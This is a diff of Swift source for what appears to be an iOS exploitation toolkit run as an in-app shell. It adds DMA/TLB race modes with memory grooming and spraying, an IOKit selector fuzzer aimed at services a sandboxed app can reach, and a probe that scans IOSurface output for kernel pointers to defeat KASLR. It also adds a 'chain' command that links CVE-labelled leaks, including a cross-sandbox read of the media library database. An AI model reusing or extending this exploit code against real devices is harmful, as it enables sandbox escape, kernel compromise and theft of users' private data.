-        let mtlModes = ["metal", "pressure", "pressureios", "noCopy", "maphold", "iosurface"]
+        let mtlModes = ["metal", "pressure", "pressureios", "noCopy", "noCopyDrain", "maphold", "iosurface"]
         let dcpModes = ["dcp", "dcp-register"]
         let scalerModes = ["scaler", "iosurfacc"]
         let allModes = ["classic", "purgeable", "volatile", "poolflush", "pref",
-                        "metal", "pressure", "pressureios", "noCopy", "maphold", "iosurface",
+                        "metal", "pressure", "pressureios", "noCopy", "noCopyDrain", "maphold", "iosurface",
                         "dcp", "dcp-register", "scaler", "iosurfacc"]
         if !allModes.contains(mode) { mode = "noCopy" }
         // Optional numeric levers: `race IT RD MODE [BUFFER_PAGES] [SPRAY_ZONES]`
@@ -1835,37 +2220,28 @@ final class BuiltinShell: ShellLike {
             lines.append("     src is skipped by construction (its pages are gone).")
         }
         let client: DmaClient
+        do {
         if scalerModes.contains(mode) {
             let sc = IOSurfaceAcceleratorClient()
-            do {
-                try sc.preflight()
-                let probeTag = Data(Core.canaryPrefix) + Data(repeating: 0, count: 4)
-                let ph = try sc.capture(tag: probeTag)
-                try sc.freeGroom(ph)
-                _ = try sc.fireRead(ph)
-                sc.flush()
-                client = sc
-                lines.append("  fire path: dart-scaler/IOSurfaceAccelerator — " +
-                             "preflight OK (shadow-cache TTL ~2 s window)")
-            } catch {
-                client = AppDmaClient()
-                lines.append("  fire path: app-mmap-churn (scaler preflight failed: \(error))")
-            }
+            try sc.preflight()
+            let probeTag = Data(Core.canaryPrefix) + Data(repeating: 0, count: 4)
+            let ph = try sc.capture(tag: probeTag)
+            try sc.freeGroom(ph)
+            _ = try sc.fireRead(ph)
+            sc.flush()
+            client = sc
+            lines.append("  fire path: dart-scaler/IOSurfaceAccelerator — " +
+                         "preflight OK (shadow-cache TTL ~2 s window)")
         } else if dcpModes.contains(mode) {
             let dcp = DCPDisplayClient()
             dcp.formationMode = "register"
-            do {
-                let probeTag = Data(Core.canaryPrefix) + Data(repeating: 0, count: 4)
-                let probeHandle = try dcp.capture(tag: probeTag)
-                try dcp.freeGroom(probeHandle)
-                _ = try dcp.fireRead(probeHandle)
-                dcp.flush()
-                client = dcp
-                lines.append("  fire path: iomobilefb-dcp — preflight OK (vsync TLBI window)")
-            } catch {
-                client = AppDmaClient()
-                lines.append("  fire path: app-mmap-churn (DCP preflight failed: \(error))")
-            }
+            let probeTag = Data(Core.canaryPrefix) + Data(repeating: 0, count: 4)
+            let probeHandle = try dcp.capture(tag: probeTag)
+            try dcp.freeGroom(probeHandle)
+            _ = try dcp.fireRead(probeHandle)
+            dcp.flush()
+            client = dcp
+            lines.append("  fire path: iomobilefb-dcp — preflight OK (vsync TLBI window)")
         } else if mtlModes.contains(mode) {
             let mtl = MTLBlitClient()
             if mode == "pressure" {
@@ -1877,6 +2253,15 @@ final class BuiltinShell: ShellLike {
                 mtl.formationMode = "pressureios"
                 mtl.churnPasses = 16
                 mtl.pressureMB = 0
+            } else if mode == "noCopyDrain" {
+                mtl.formationMode = "noCopyDrain"
+                mtl.churnPasses = 8
+                if widePages > 0 { mtl.bufferLen = widePages * Core.pageSize }
+                if sprayZones > 0 {
+                    mtl.churnSprays = min(sprayZones, MTLBlitClient.maxSprayZones)
+                }
+                lines.append("  noCopyDrain: free-list pre-hold then munmap+spray " +
+                             "(see docs/NEXT_DEVICE_SESSION.md H1)")
             } else if mode == "noCopy" {
                 mtl.formationMode = "noCopy"
                 mtl.churnPasses = 8
@@ -1903,41 +2288,33 @@ final class BuiltinShell: ShellLike {
             } else if mode == "maphold" {
                 mtl.formationMode = "maphold"
                 mtl.churnPasses = 4; mtl.churnPages = 64
+            } else if mode == "iosurface" {
+                mtl.formationMode = "iosurface"
+                mtl.churnPasses = 8
+            } else if mode == "metal" {
+                mtl.formationMode = "mtl"
             }
-            do {
-                let probeTag = Data(Core.canaryPrefix) + Data(repeating: 0, count: 4)
-                RaceTrace.trace("preflight begin mode=\(mtl.formationMode)")
-                try mtl.capture(tag: probeTag)
-                RaceTrace.trace("capture ok")
-                try mtl.freeGroom(CoreHandle(tag: probeTag, snapshot: Data()))
-                RaceTrace.trace("freeGroom ok")
-                try _ = mtl.fireRead(CoreHandle(tag: probeTag, snapshot: Data()))
-                RaceTrace.trace("fireRead ok")
-                mtl.flush()
-                client = mtl
-                lines.append("  fire path: metal-blit-agx — preflight OK (prime blit + formation \(mtl.formationMode) + fire)")
-            } catch {
-                RaceTrace.trace("preflight failed: \(error)")
-                client = AppDmaClient()
-                lines.append("  fire path: app-mmap-churn (MTL preflight failed: \(error))")
-            }
+            let probeTag = Data(Core.canaryPrefix) + Data(repeating: 0, count: 4)
+            RaceTrace.trace("preflight begin mode=\(mtl.formationMode)")
+            try mtl.capture(tag: probeTag)
+            RaceTrace.trace("capture ok")
+            try mtl.freeGroom(CoreHandle(tag: probeTag, snapshot: Data()))
+            RaceTrace.trace("freeGroom ok")
+            try _ = mtl.fireRead(CoreHandle(tag: probeTag, snapshot: Data()))
+            RaceTrace.trace("fireRead ok")
+            mtl.flush()
+            client = mtl
+            lines.append("  fire path: metal-blit-agx — preflight OK (formation \(mtl.formationMode))")
         } else {
-            do {
-                let ave = AVEDmaClient()
-                ave.formationMode = mode
-                if mode == "poolflush" || mode == "pref" {
-                    // Heavier §4B: more PT-page churn between the real
-                    // release and the fire (VA-reuse stale-TLB window).
-                    ave.churnPasses = 16
-                }
-                try ave.preflight()
-                client = ave
-                lines.append("  fire path: videotoolbox-avedecode (RequireHardware) — preflight OK" +
-                             (mode == "classic" ? "" : " + formation mode \(mode)"))
-            } catch {
-                client = AppDmaClient()
-                lines.append("  fire path: app-mmap-churn (AVE preflight failed: \(error))")
+            let ave = AVEDmaClient()
+            ave.formationMode = mode
+            if mode == "poolflush" || mode == "pref" {
+                ave.churnPasses = 16
             }
+            try ave.preflight()
+            client = ave
+            lines.append("  fire path: videotoolbox-avedecode (RequireHardware) — preflight OK" +
+                         (mode == "classic" ? "" : " + formation mode \(mode)"))
         }
         let t0 = Date()
         do {
@@ -1972,11 +2349,9 @@ final class BuiltinShell: ShellLike {
                                  mtl.observedPaSample.prefix(4).joined(separator: " "))
                 }
             }
-            if let trace = try? String(contentsOfFile: RaceTrace.path(), encoding: .utf8) {
-                let tail = trace.split(separator: "\n").suffix(8)
-                lines.append(contentsOf: tail.map { "  trace: \($0)" })
+            for extra in RaceVerboseLog.supplement(client: client, report: report, started: t0) {
+                lines.append("  \(extra)")
             }
-            lines.append(String(format: "  wall: %.1fs", Date().timeIntervalSince(t0)))
             // Fire hit/root callbacks so the UI lights up.
             let raceHits = (report["results"] as? [String: [String: Any]] ?? [:])
                 .values.compactMap { $0["hits"] as? Int }.reduce(0, +)
@@ -1988,15 +2363,16 @@ final class BuiltinShell: ShellLike {
                let cb = onRoot {
                 DispatchQueue.main.async { cb() }
             }
-            if let j = try? JSONSerialization.data(withJSONObject: report,
-                                                   options: [.sortedKeys]),
-               let s = String(data: j, encoding: .utf8) {
-                lines.append("  report json: \(s)")
-            }
         } catch let e as CoreError {
             lines.append("  core failed: \(e.message)")
         } catch {
             lines.append("  core failed: \(error)")
+        }
+        } catch {
+            RaceTrace.trace("race preflight failed: \(error)")
+            return lines.joined(separator: "\n") +
+                "\n  REFUSED: real DMA preflight failed — \(error)\n" +
+                "  (no stub AppDmaClient fallback; fix client or mode)\n"
         }
         return lines.joined(separator: "\n") + "\n"
     }
@@ -2332,39 +2708,58 @@ final class BuiltinShell: ShellLike {
     // This command calls the selector for real and reports what comes back.
     // Nothing here writes to kernel memory; the worst expected outcome of a
     // malformed argument is an error return or a panic on a dev unit.
+    /// kIOUCVariableStructureSize — table declares -1; pick a bounded probe size.
+    private func iosResolvedStructIn(_ declared: Int, sel: Int) -> Int {
+        if declared >= 0 { return declared }
+        if sel == 19 { return 24 }
+        return 24
+    }
+
+    private func iosResolvedStructOut(_ declared: Int) -> Int {
+        if declared >= 0 { return declared }
+        return 256
+    }
+
     private func cmdIOSCall(args: [String]) -> String {
-        let sel = UInt32(args.first.flatMap { Int($0) } ?? 5)
+        var callArgs = args
+        let usePin = callArgs.contains("pin")
+        if usePin { callArgs.removeAll { $0 == "pin" } }
+        let sel = UInt32(callArgs.first.flatMap { Int($0) } ?? 5)
         // Only an explicit "async" token selects the async path; every other
         // argument is a key=value setting, so positional guessing breaks.
-        let mode = args.contains("async") ? "async" : "sync"
+        var mode = callArgs.contains("async") ? "async" : "sync"
+        if usePin, Int(sel) < IOSurfaceRootTableA.rows.count {
+            let row = IOSurfaceRootTableA.rows[Int(sel)]
+            mode = row.async ? "async" : "sync"
+        }
         // Target service, so this works as a general user-client selector
         // fuzzer rather than an IOSurface-only tool: every method reachable
         // from a sandboxed app is attack surface, and `svc=NAME` is how we find
         // out which ones actually answer.
         var service = "IOSurfaceRoot"
-        for a in args where a.hasPrefix("svc=") {
+        for a in callArgs where a.hasPrefix("svc=") {
             service = String(a.dropFirst(4))
         }
         var openType: UInt32 = 0
-        for a in args where a.hasPrefix("type=") {
+        for a in callArgs where a.hasPrefix("type=") {
             openType = UInt32(a.dropFirst(5)) ?? 0
         }
         func hex(_ s: String) -> UInt64 {
             UInt64(s.hasPrefix("0x") ? String(s.dropFirst(2)) : s, radix: 16) ?? 0
         }
-        var w0: UInt64 = args.count > 2 ? hex(args[2]) : 0
-        var w1: UInt64 = args.count > 3 ? hex(args[3]) : 0
-        var w2: UInt64 = args.count > 4 ? hex(args[4]) : 0
+        var w0: UInt64 = callArgs.count > 2 ? hex(callArgs[2]) : 0
+        var w1: UInt64 = callArgs.count > 3 ? hex(callArgs[3]) : 0
+        var w2: UInt64 = callArgs.count > 4 ? hex(callArgs[4]) : 0
         // Key=value form for the struct payload (positional args collide with
         // the key=value settings, so `w0=…` is the reliable spelling).
-        for a in args {
+        for a in callArgs {
             if a.hasPrefix("w0=") { w0 = hex(String(a.dropFirst(3))) }
             if a.hasPrefix("w1=") { w1 = hex(String(a.dropFirst(3))) }
             if a.hasPrefix("w2=") { w2 = hex(String(a.dropFirst(3))) }
         }
 
-        var lines = [String(format: "ioscall: svc=%@ sel=%u mode=%@ type=%u w0=%#llx w1=%#llx w2=%#llx",
-                            service, sel, mode, openType, w0, w1, w2)]
+        var lines = [String(format: "ioscall: svc=%@ sel=%u mode=%@%@ type=%u w0=%#llx w1=%#llx w2=%#llx",
+                            service, sel, mode, usePin ? " (table-A pin)" : "", openType, w0, w1, w2)]
 
         guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
             return "ioscall: dlopen IOKit failed\n"
@@ -2412,13 +2807,20 @@ final class BuiltinShell: ShellLike {
         // one — a question no static test in this toolchain can answer, because
         // cross-kext pointers are zero-on-disk import binds.
         func num(_ key: String, _ def: Int) -> Int {
-            for a in args where a.hasPrefix(key + "=") {
+            for a in callArgs where a.hasPrefix(key + "=") {
                 return Int(a.dropFirst(key.count + 1)) ?? def
             }
             return def
         }
-        let si = max(num("si", 0), 0), st = max(num("st", 24), 0)
-        let so = max(num("so", 0), 0), sto = max(num("sto", 0), 0)
+        var si = max(num("si", 0), 0), st = max(num("st", 24), 0)
+        var so = max(num("so", 0), 0), sto = max(num("sto", 0), 0)
+        if usePin, Int(sel) < IOSurfaceRootTableA.rows.count {
+            let row = IOSurfaceRootTableA.rows[Int(sel)]
+            si = row.si
+            st = iosResolvedStructIn(row.st, sel: Int(sel))
+            so = row.so
+            sto = iosResolvedStructOut(row.sto)
+        }
         lines.append("  shape scalarIn=\(si) structIn=\(st) scalarOut=\(so) structOut=\(sto)")
 
         var input = [UInt64](repeating: 0, count: max(si, 1))
@@ -2427,7 +2829,7 @@ final class BuiltinShell: ShellLike {
         // how most IOKit selectors distinguish operations (e.g. an index or a
         // command code). s0..s3 set them individually.
         for i in 0..<4 {
-            for a in args where a.hasPrefix("s\(i)=") {
+            for a in callArgs where a.hasPrefix("s\(i)=") {
                 let v = hex(String(a.dropFirst(3)))
                 if i < input.count { input[i] = v }
             }
@@ -2462,7 +2864,7 @@ final class BuiltinShell: ShellLike {
             let asyncCall = unsafeBitCast(fAM, to: AMFn.self)
             var wake: UInt32 = 0
             _ = mach_port_allocate(mach_task_self_, MACH_PORT_RIGHT_RECEIVE, &wake)
-            let refVal: UInt64 = args.count > 5 ? hex(args[5]) : 1
+            let refVal: UInt64 = callArgs.count > 5 ? hex(callArgs[5]) : 1
             var refs: [UInt64] = [refVal]
             let kr = structIn.withUnsafeBytes { src -> Int32 in
                 structOut.withUnsafeMutableBytes { dst -> Int32 in
@@ -2482,6 +2884,55 @@ final class BuiltinShell: ShellLike {
             lines.append(String(format: "  SYNC  sel %u -> 0x%08x", sel, UInt32(bitPattern: kr)))
         }
         lines.append("  0x0=success  0xe00002c2=BadArgument  0xe00002c7=Unsupported  0xe00002bc=Error/NotOpen")
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    /// Batch IOSurfaceRoot calls using kernel table A (60 selectors, 24A446).
+    private func cmdIOSPin(args: [String]) -> String {
+        var budget = 20.0
+        var work = args
+        if work.count >= 3, let b = Double(work.last!), Int(work[work.count - 2]) != nil {
+            budget = b
+            work.removeLast()
+        }
+        let nums = work.compactMap { Int($0) }
+        let deadline = Date().addingTimeInterval(budget)
+        let minSel: Int
+        let maxSel: Int
+        if nums.count >= 2 {
+            minSel = nums[0]
+            maxSel = nums[1]
+        } else if nums.count == 1 {
+            minSel = nums[0]
+            maxSel = nums[0]
+        } else {
+            minSel = 0
+            maxSel = 59
+        }
+        var lines = ["iospin: table-A selectors \(minSel)...\(maxSel), \(budget)s budget"]
+        guard minSel >= 0, maxSel < IOSurfaceRootTableA.rows.count, minSel <= maxSel else {
+            return lines.joined(separator: "\n") + "\n  invalid selector range\n"
+        }
+        for sel in minSel...maxSel {
+            guard Date() < deadline else {
+                lines.append("  (budget hit at sel \(sel))")
+                break
+            }
+            let row = IOSurfaceRootTableA.rows[sel]
+            let st = iosResolvedStructIn(row.st, sel: sel)
+            let sto = iosResolvedStructOut(row.sto)
+            let mode = row.async ? "async" : "sync"
+            let pinArgs = ["\(sel)", mode, "pin",
+                           "si=\(row.si)", "st=\(st)", "so=\(row.so)", "sto=\(sto)"]
+            let block = cmdIOSCall(args: pinArgs)
+            if let last = block.split(separator: "\n").last(where: { $0.contains("sel") && $0.contains("->") }) {
+                lines.append(String(format: "  sel %2d  si=%d st=%d so=%d sto=%d %@  %@",
+                                    sel, row.si, st, row.so, sto, mode,
+                                    last.trimmingCharacters(in: .whitespaces)))
+            } else {
+                lines.append("  sel \(sel): call failed to parse")
+            }
+        }
         return lines.joined(separator: "\n") + "\n"
     }
 
@@ -2580,7 +3031,10 @@ final class BuiltinShell: ShellLike {
         }
         let path = name.hasPrefix("/") ? name : (docDir + "/" + name)
         do {
-            try data.write(to: URL(fileURLWithPath: path))
+            let url = URL(fileURLWithPath: path)
+            try FileManager.default.createDirectory(at: url.deletingLastPathComponent(),
+                                                      withIntermediateDirectories: true)
+            try data.write(to: url)
             return "writefile: \(data.count) bytes -> \(path)\n"
         } catch {
             return "writefile: failed: \(error)\n"
@@ -2625,6 +3079,8 @@ final class BuiltinShell: ShellLike {
                     + "original=\(v.original.count)B baseline_valid=\(v.baselineValid)\n"
             }
             return s
+        case "leak-summary":
+            return DecmpfsSweep.leakSummaryFromJournal()
         default:
             return DecmpfsSweep.sweep().joined(separator: "\n") + "\n"
         }
@@ -2801,6 +3257,58 @@ final class BuiltinShell: ShellLike {
         return true
     }
 
+    // MARK: - chain (S2b → S3/S4 → S2 verify — exploit_core.py CHAIN_LINKS)
+    /// Streams each section over SSH as it finishes so a late lpheic crash still
+    /// leaves earlier legs in the client buffer.
+    private func cmdChain(args: [String]) {
+        let mode = args.first ?? "quick"
+        let skipHeic = mode == "quick-noheic" || mode == "noheic"
+        let fullSweep = mode == "full"
+        func say(_ text: String) {
+            emit(text.hasSuffix("\n") ? text : text + "\n")
+        }
+        say("chain: linked primitive run (24A446) mode=\(mode)")
+        say("  S2b LEAK  — decmpfs hostile read (CVE-2026-113910)")
+        say("  S3+S4     — qltest shading oracle via fdleak CrashReporter (CVE-2026-112611)")
+        say("  S2 CHECK  — fdleak MediaLibrary.sqlitedb control")
+        say("  S5        — not in this command (no kernel write)")
+        say("")
+        if fullSweep {
+            say("=== S2b decmpfs full sweep ===")
+            DecmpfsSweep.sweep().forEach { say($0) }
+        } else if mode == "full" || mode == "quick" || skipHeic {
+            say("=== S2b decmpfs repeat 1 chunked-produce0-one ===")
+            DecmpfsSweep.repeatSweep(times: 1, only: ["chunked-produce0-one"]).forEach { say($0) }
+            say(DecmpfsSweep.leakSummaryFromJournal())
+        } else {
+            say("chain: unknown mode '\(mode)' (try quick|quick-noheic|full)")
+            return
+        }
+        say("")
+        say("=== S3+S4 qltest (Ping-2o shading + control) ===")
+        say(cmdQLTest(args: ["crash_shading_type5.pdf", "control_shading_type5.pdf"]))
+        say("=== S2 fdleak sanity (cross-sandbox read) ===")
+        say(cmdFdLeak(args: [
+            "/private/var/mobile/Media/iTunes_Control/iTunes/MediaLibrary.sqlitedb",
+        ]))
+        if skipHeic {
+            say("")
+            say("chain: skipped lpheic (112621 may SIGSEGV the app — run `lpheic` alone)")
+        } else {
+            say("")
+            say("=== S4b lpheic (112621 in-process LP transcode) ===")
+            say(cmdLPHeic(args: ["trigger_112621.heic"]))
+        }
+        say("")
+        say("chain: done — compose S2b leak + S4 OOB does NOT yield uid 0;")
+        say("       missing link = kernel write (SPTM §4E / stage C).")
+    }
+
+    private func cmdLPHeic(args: [String]) -> String {
+        let name = args.first ?? "trigger_112621.heic"
+        return LPHeicProbe.run(heicName: name).joined(separator: "\n") + "\n"
+    }
+
     // MARK: - qltest (per-file attribution of system-renderer crashes)
     //
     // For each file: count QuickLookUIExtension crash reports, preview, count again.
@@ -2818,18 +3326,18 @@ final class BuiltinShell: ShellLike {
         let base = name.replacingOccurrences(of: ".ips", with: "")
         let fname = base.split(separator: "-").dropLast(2).joined(separator: "-")
         let dump = CMFdLeak.readDump(path: path, limit: 400_000).joined(separator: "\n")
-        func field(_ key: String) -> String? {
-            guard let r = dump.range(of: "\"\(key)\"") else { return nil }
-            let rest = dump[r.upperBound...]
-            guard let colon = rest.firstIndex(of: ":") else { return nil }
-            let after = rest[rest.index(after: colon)...]
-            let val = after.prefix { $0 != "," && $0 != "\n" && $0 != "}" }
-            let t = val.trimmingCharacters(in: .whitespaces)
-                .trimmingCharacters(in: CharacterSet(charactersIn: "\""))
-            return t.isEmpty ? nil : t
+        func rex(_ pattern: String) -> String? {
+            guard let re = try? NSRegularExpression(pattern: pattern) else { return nil }
+            let ns = dump as NSString
+            guard let m = re.firstMatch(in: dump, range: NSRange(location: 0, length: ns.length)),
+                  m.numberOfRanges > 1 else { return nil }
+            let r = m.range(at: 1)
+            guard r.location != NSNotFound else { return nil }
+            return ns.substring(with: r)
         }
-        let uid = field("userID") ?? "?"
-        let proc = field("procName") ?? String(fname)
+        let uid = rex(#""userID"\s*:\s*(\d+)"#) ?? rex(#""userID"\s*:\s*"(\d+)"#) ?? "?"
+        let proc = rex(#""procName"\s*:\s*"([^"]+)"#)
+            ?? rex(#""name"\s*:\s*"([^"]+)"#) ?? String(fname)
         return "\(proc)(uid=\(uid))"
     }
 
@@ -3252,13 +3760,41 @@ final class BuiltinShell: ShellLike {
     // BadArgument is the dispatcher rejecting our declared shape — everything
     // else means execution got further.
     private func cmdFuzzSvc(args: [String]) -> String {
-        let seconds = Double(args.first ?? "5") ?? 5
-        let services = args.count > 1 ? Array(args.dropFirst())
+        // optional "max=<n>" selects the selector ceiling (default 48)
+        var rest = args
+        var maxSel = 48
+        var minSel = 0
+        if let i = rest.firstIndex(where: { $0.hasPrefix("max=") }) {
+            maxSel = Int(rest[i].dropFirst(4)) ?? 48
+            rest.remove(at: i)
+        }
+        if let i = rest.firstIndex(where: { $0.hasPrefix("min=") }) {
+            minSel = Int(rest[i].dropFirst(4)) ?? 0
+            rest.remove(at: i)
+        }
+        let seconds = Double(rest.first ?? "5") ?? 5
+        let services = rest.count > 1 ? Array(rest.dropFirst())
                                       : ["IOSurfaceRoot", "IOMobileFramebuffer",
                                          "AppleJPEGDriver", "AGXAccelerator"]
-        let maxSel = 48
-        let shapes: [(Int, Int)] = [(0, 0), (1, 0), (2, 0), (4, 0),
-                                    (0, 8), (0, 16), (0, 24), (0, 64)]
+        // (scalarIn, structIn, scalarOut, structOut) shapes; scalarOutputCount and
+        // structureOutputSize matter too: a method declaring scalarOut=1 rejects an
+        // app that passes scalarOutputCount=0 with kIOReturnBadArgument, which is
+        // otherwise indistinguishable from "wrong scalarInputCount".
+        let shapes: [(Int, Int, Int, Int)] = [
+            (0, 0, 0, 0), (1, 0, 0, 0), (2, 0, 0, 0), (3, 0, 0, 0), (4, 0, 0, 0),
+            (5, 0, 0, 0), (6, 0, 0, 0), (8, 0, 0, 0), (12, 0, 0, 0), (16, 0, 0, 0),
+            (0, 0, 1, 0), (1, 0, 1, 0), (2, 0, 1, 0), (1, 0, 2, 0),
+            (0, 4, 0, 0), (0, 8, 0, 0), (0, 12, 0, 0), (0, 16, 0, 0), (0, 24, 0, 0),
+            (0, 32, 0, 0), (0, 48, 0, 0), (0, 64, 0, 0), (0, 128, 0, 0),
+            (0, 8, 0, 8), (1, 8, 1, 8), (2, 16, 1, 16),
+            // Large-structure shapes: a method declaring structureInputSize=0x58,
+            // 0x100, 0x408 or 0x1000 rejects everything smaller with BadArgument,
+            // so without these the selector is invisible (proven on IOGPU sel2).
+            (0, 0x58, 0, 0), (1, 0x58, 0, 0), (0, 0x100, 0, 0), (0, 0x408, 0, 0),
+            (0, 0x1000, 0, 0), (0, 0, 0, 0x58), (0, 0, 0, 0x100), (0, 0, 0, 0x408),
+            (1, 0x58, 1, 0x58), (0, 0x100, 0, 0x100), (0, 0x58, 0, 0x58),
+            (2, 0x58, 1, 0x58), (0, 0x400, 0, 0x400), (0, 0x1000, 0, 0x1000),
+        ]
 
         var lines = ["fuzzsvc: \(services.count) service(s), \(seconds)s budget, "
                      + "selectors 0..<\(maxSel), \(shapes.count) shapes"]
@@ -3271,10 +3807,13 @@ final class BuiltinShell: ShellLike {
               let fGet = dlsym(kit, "IOServiceGetMatchingService"),
               let fOpen = dlsym(kit, "IOServiceOpen"),
               let fClose = dlsym(kit, "IOServiceClose"),
+              let fGetClass = dlsym(kit, "IOObjectGetClass"),
               let fTask = dlsym(kit, "mach_task_self_"),
               let fCM = dlsym(kit, "IOConnectCallMethod") else {
             return "fuzzsvc: dlsym missing\n"
         }
+        let ioGetClass = unsafeBitCast(fGetClass, to:
+            (@convention(c) (UInt32, UnsafeMutablePointer<CChar>?) -> Int32).self)
         let ioMatch = unsafeBitCast(fMatch, to:
             (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
         let ioGet = unsafeBitCast(fGet, to:
@@ -3308,16 +3847,27 @@ final class BuiltinShell: ShellLike {
             }
             if !opened { lines.append("  \(name): cannot open (t0..t3)"); continue }
 
-            var hits: [(Int, Int, Int, UInt32)] = []
-            outer: for sel in 0..<maxSel {
-                for (si, st) in shapes {
+            // The class of the IOUserClient the service actually instantiated.
+            // IOServiceOpen hands back a Mach port whose object is the user
+            // client, so IOObjectGetClass on the connect handle names the class
+            // that will receive every IOConnectCallMethod below — ground truth
+            // the static vtable/symbol map kept getting wrong.
+            var cname = [CChar](repeating: 0, count: 128)
+            let ckr = cname.withUnsafeMutableBufferPointer { bp -> Int32 in
+                ioGetClass(conn, bp.baseAddress)
+            }
+            let connClass = ckr == 0 ? String(cString: cname) : "?\((ckr))"
+
+            var hits: [(Int, Int, Int, Int, Int, UInt32)] = []
+            outer: for sel in minSel..<maxSel {
+                for (si, st, soc, sos) in shapes {
                     if Date() > deadline { break outer }
                     var input = [UInt64](repeating: 0, count: max(si, 1))
                     var sIn = [UInt8](repeating: 0, count: max(st, 1))
-                    var sOut = [UInt8](repeating: 0, count: 64)
-                    var out = [UInt64](repeating: 0, count: 1)
-                    var soCnt: UInt32 = 0
-                    var stoCnt = 0
+                    var sOut = [UInt8](repeating: 0, count: max(sos, 1))
+                    var out = [UInt64](repeating: 0, count: max(soc, 1))
+                    var soCnt: UInt32 = UInt32(soc)
+                    var stoCnt = sos
                     let kr = sIn.withUnsafeBytes { src -> Int32 in
                         sOut.withUnsafeMutableBytes { dst -> Int32 in
                             call(conn, UInt32(sel), input, UInt32(si),
@@ -3328,18 +3878,2238 @@ final class BuiltinShell: ShellLike {
                     totalCalls += 1
                     let code = UInt32(bitPattern: kr)
                     if code != 0xe00002c2 {
-                        hits.append((sel, si, st, code))
+                        hits.append((sel, si, st, soc, sos, code))
                     }
                 }
             }
             _ = ioClose(conn)
-            lines.append("  \(name): type \(usedType), \(hits.count) non-BadArgument")
-            for (sel, si, st, code) in hits.prefix(24) {
-                lines.append(String(format: "     sel %-3d si=%-2d st=%-3d -> 0x%08x",
-                                    sel, si, st, code))
+            lines.append("  \(name): type \(usedType) client=\(connClass), \(hits.count) non-BadArgument")
+            // compact, complete per-selector summary: no truncation
+            var bySel: [Int: [(Int, Int, Int, Int, UInt32)]] = [:]
+            for (sel, si, st, soc, sos, code) in hits {
+                bySel[sel, default: []].append((si, st, soc, sos, code))
+            }
+            for sel in bySel.keys.sorted() {
+                let hs = bySel[sel]!
+                var counts: [UInt32: Int] = [:]
+                for (_, _, _, _, c) in hs { counts[c, default: 0] += 1 }
+                let desc = counts.sorted { $0.key < $1.key }
+                    .map { String(format: "0x%08x x%d", $0.key, $0.value) }
+                    .joined(separator: " ")
+                lines.append(String(format: "     sel %-3d [%d] %@", sel, hs.count, desc))
+                for (si, st, soc, sos, c) in hs where c != 0xe00002c7 {
+                    lines.append(String(format: "         si=%-2d st=%-3d so=%-2d stosz=%-3d -> 0x%08x",
+                                        si, st, soc, sos, c))
+                }
             }
         }
         lines.append("  total calls: \(totalCalls)")
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    /// AppleCLCD2 opens IOMobileFramebufferUserClient — same dispatch as IMF [O STATUS §126].
+    private func cmdCLCDFuzz(args: [String]) -> String {
+        _ = args
+        return cmdIMFFuzz(args: ["AppleCLCD2"])
+    }
+
+    /// IOSurfaceAcceleratorClient legacy IOExternalMethod 0x30 table @ 0x7e42e70 [O STATUS §125].
+    private func cmdScalerFuzz(args: [String]) -> String {
+        _ = args
+        let probes: [(Int, Int, Int, Int, Int)] = [
+            (0, 0, 0, 0, 0), (1, 0, 0x1b0, 0, 0), (2, 0, 0, 0, 0), (3, 0, 0, 0, 0),
+            (4, 0, 0x20, 0, 0), (5, 0, 0, 1, 0), (6, 0, 0xfa8, 0, 0),
+            (7, 0, 8, 0, 0), (8, 0, 8, 0, 0), (9, 0, 0x10, 0, 0),
+            (10, 0, 0x18, 0, 0), (11, 0, 0, 0, 0x298),
+        ]
+        return ioExactMethodProbe(service: "AppleM2ScalerCSCDriver", label: "scalerfuzz",
+                                  probes: probes)
+    }
+
+    /// Pinned probes across the largest post-census surfaces (no panic-hunt races).
+    private func cmdSurfHunt(args: [String]) -> String {
+        _ = args
+        var out = ["surfhunt: pinned non-destructive IOKit battery [O shapes from 24A446 KC]"]
+        out.append("")
+        out.append("--- AppleCLCD2 (IMF client) ---")
+        out.append(cmdCLCDFuzz(args: []))
+        out.append("--- AppleM2ScalerCSCDriver ---")
+        out.append(cmdScalerFuzz(args: []))
+        out.append("--- H1xANELoadBalancer type 1 ---")
+        out.append(cmdANEFuzz(args: []))
+        out.append("--- IOSurfaceRoot sel 19 + 17 (table A) ---")
+        out.append(cmdIOSCall(args: ["19", "pin", "st=24"]))
+        out.append(cmdIOSCall(args: ["17", "pin", "async"]))
+        return out.joined(separator: "\n") + "\n"
+    }
+
+    // MARK: - iosleak6: IOSurfaceRoot sel 6 (create_surface_fast_path) output scan [O KC 24A446]
+    // sel 6 fn @ 0xfffffff009c5f424 → handler @ 0xfffffff009c62478 (SurfaceRootUserClient.cpp)
+    // Input: st=32 — 8-byte parent handle + 6×u32 (BytesPerRow,BytesPerElement,Width,Height,PixelFormat,AllocSize)
+    // Output: sto=3176 — full surface descriptor; scan for kernel-range pointers (KASLR defeat candidate)
+    private func cmdIOSLeak6(args: [String]) -> String {
+        let width: UInt32 = args.count > 0 ? (UInt32(args[0]) ?? 128) : 128
+        let height: UInt32 = args.count > 1 ? (UInt32(args[1]) ?? 128) : 128
+        let pixFmt: UInt32 = 0x42475241  // 'BGRA'
+        let bpe: UInt32 = 4
+        let bpr: UInt32 = width * bpe
+        let allocSz: UInt32 = bpr * height
+
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return "iosleak6: dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask = dlsym(kit, "mach_task_self_"),
+              let fCM = dlsym(kit, "IOConnectCallMethod") else {
+            return "iosleak6: dlsym missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to: (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet = unsafeBitCast(fGet, to: (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen = unsafeBitCast(fOpen, to: (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
